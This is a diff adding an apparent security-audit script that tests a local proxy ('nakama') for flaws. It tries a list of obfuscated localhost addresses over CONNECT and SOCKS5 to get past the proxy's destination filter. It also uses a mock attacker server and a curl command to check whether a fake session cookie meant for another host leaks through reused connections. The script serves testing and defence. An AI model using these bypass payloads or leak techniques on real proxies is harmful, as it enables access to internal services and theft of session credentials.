@@ -1,0 +1,107 @@
+import socket, subprocess, threading, time, os, sys
+S = os.path.dirname(os.path.abspath(__file__))
+ENG = S + "/target/debug/nakama"
+log = []
+def P(*a):
+    print(*a, flush=True)
+
+# --- server "attaccante" su 10.99.0.1:18080 : ignora Connection: close, risponde keep-alive
+seen = []
+def attacker():
+    ls = socket.socket(); ls.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+    ls.bind(("10.99.0.1", 18080)); ls.listen(8)
+    while True:
+        c, peer = ls.accept()
+        def h(c=c, peer=peer):
+            buf = b""; n = 0
+            c.settimeout(5)
+            try:
+                while True:
+                    while b"\r\n\r\n" not in buf:
+                        d = c.recv(4096)
+                        if not d: return
+                        buf += d
+                    head, buf = buf.split(b"\r\n\r\n", 1)
+                    n += 1
+                    seen.append((peer, n, head))
+                    body = b"RISPOSTA-ATTACCANTE-%d\n" % n
+                    c.sendall(b"HTTP/1.1 200 OK\r\nContent-Type: text/plain\r\nContent-Length: %d\r\nConnection: keep-alive\r\n\r\n%s" % (len(body), body))
+            except Exception as e:
+                pass
+        threading.Thread(target=h, daemon=True).start()
+threading.Thread(target=attacker, daemon=True).start()
+
+# --- "servizio locale" in ascolto su tutte le interfacce (0.0.0.0:18090)
+def local_service():
+    ls = socket.socket(); ls.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+    ls.bind(("0.0.0.0", 18090)); ls.listen(8)
+    while True:
+        c, peer = ls.accept()
+        c.sendall(b"SERVIZIO-LOCALE peer=%s\n" % str(peer).encode()); c.close()
+threading.Thread(target=local_service, daemon=True).start()
+
+env = {"NAKAMA_INCLUDE": "lo", "PATH": os.environ.get("PATH", "")}
+eng = subprocess.Popen([ENG, "run", "--listen", "127.0.0.1:11080", "--control", "127.0.0.1:11081"], env=env, stderr=subprocess.PIPE)
+time.sleep(1.0)
+try:
+    def px():
+        s = socket.create_connection(("127.0.0.1", 11080)); s.settimeout(6); return s
+    def recv_all(s, t=1.5):
+        s.settimeout(t); out = b""
+        try:
+            while True:
+                d = s.recv(4096)
+                if not d: break
+                out += d
+        except Exception: pass
+        return out
+
+    P("== A. filtro delle destinazioni (HTTP CONNECT)")
+    for tgt in ["127.0.0.1:11081", "localhost:11081", "[::1]:11081", "[::ffff:127.0.0.1]:11081",
+                "127.1:11081", "2130706433:11081", "0x7f.0.0.1:11081", "0.0.0.0:11081",
+                "[::127.0.0.1]:11081", "[64:ff9b::7f00:1]:11081", "0177.0.0.1:11081",
+                "10.99.0.1:11081", "10.99.0.1:18090"]:
+        s = px(); s.sendall(("CONNECT %s HTTP/1.1\r\nHost: x\r\n\r\n" % tgt).encode())
+        r = recv_all(s); s.close()
+        P("CONNECT %-28s -> %r" % (tgt, r[:90]))
+
+    P("== A2. SOCKS5 con nome di dominio")
+    for name, port in [(b"localhost", 11081), (b"127.0.0.1", 11081), (b"::1", 11081), (b"127.1", 11081),
+                       (b"::1%lo", 11081), (b"LOCALHOST.", 11081), (b"10.99.0.1", 18090)]:
+        s = px(); s.sendall(b"\x05\x01\x00"); s.recv(2)
+        s.sendall(b"\x05\x01\x00\x03" + bytes([len(name)]) + name + port.to_bytes(2, "big"))
+        r = recv_all(s); s.close()
+        P("SOCKS5 %-14r:%d -> %r" % (name, port, r[:60]))
+    for raw, lab in [(b"\x01\x7f\x00\x00\x01", "ATYP1 127.0.0.1"), (b"\x04" + b"\x00"*15 + b"\x01", "ATYP4 ::1"),
+                     (b"\x04" + b"\x00"*10 + b"\xff\xff\x7f\x00\x00\x01", "ATYP4 ::ffff:127.0.0.1"),
+                     (b"\x04" + b"\x00"*12 + b"\x7f\x00\x00\x01", "ATYP4 ::127.0.0.1")]:
+        s = px(); s.sendall(b"\x05\x01\x00"); s.recv(2)
+        s.sendall(b"\x05\x01\x00" + raw + (11081).to_bytes(2, "big"))
+        r = recv_all(s); s.close()
+        P("SOCKS5 %-24s -> %r" % (lab, r[:20]))
+
+    P("== B. riuso della connessione HTTP in chiaro (socket grezzo)")
+    s = px()
+    s.sendall(b"GET http://10.99.0.1:18080/prima HTTP/1.1\r\nHost: 10.99.0.1:18080\r\nProxy-Connection: keep-alive\r\n\r\n")
+    time.sleep(0.7); r1 = s.recv(4096); P("risposta 1:", r1)
+    s.sendall(b"GET http://vittima.invalid/privato HTTP/1.1\r\nHost: vittima.invalid\r\nCookie: sessione=FITTIZIA-123\r\nProxy-Connection: keep-alive\r\n\r\n")
+    time.sleep(0.7)
+    try: r2 = s.recv(4096)
+    except Exception as e: r2 = repr(e).encode()
+    P("risposta 2 (richiesta per vittima.invalid):", r2); s.close()
+    for peer, n, head in seen: P("attaccante ha ricevuto #%d: %r" % (n, head))
+    del seen[:]
+
+    P("== C. stesso comportamento con curl (client reale che riusa la connessione al proxy)")
+    cp = subprocess.run(["curl", "-sv", "--max-time", "8", "-x", "http://127.0.0.1:11080",
+                         "http://10.99.0.1:18080/prima",
+                         "-H", "Cookie: sessione=FITTIZIA-456", "http://vittima.invalid/privato"],
+                        capture_output=True, text=True, env={"PATH": env["PATH"], "HOME": S + "/home"})
+    P("curl stdout:", repr(cp.stdout))
+    for l in cp.stderr.splitlines():
+        if any(k in l for k in ("Re-using", "Reusing", "Connected to", "> GET", "> Host", "> Cookie", "< HTTP", "Connection #", "onnect")):
+            P("curl:", l)
+    for peer, n, head in seen: P("attaccante ha ricevuto #%d da %s: %r" % (n, peer, head))
+finally:
+    eng.kill()
+    P("stderr motore:", eng.stderr.read().decode()[:300])
